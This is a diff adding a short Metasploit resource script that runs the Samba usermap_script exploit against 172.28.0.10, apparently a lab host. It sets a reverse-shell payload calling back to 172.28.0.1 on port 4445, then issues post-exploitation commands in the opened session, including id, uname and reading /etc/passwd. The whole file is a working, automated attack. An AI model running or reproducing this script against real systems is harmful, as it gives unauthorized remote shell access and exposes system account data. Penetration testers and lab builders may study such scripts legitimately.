@@ -1,0 +1,12 @@
+use exploit/multi/samba/usermap_script
+set RHOSTS 172.28.0.10
+set LHOST 172.28.0.1
+set LPORT 4445
+set PAYLOAD cmd/unix/reverse
+set ExitOnSession false
+run
+sleep 8
+sessions -l
+sessions -i 1 -c "id; hostname; uname -a; cat /etc/passwd | head -5; exit"
+sleep 3
+exit
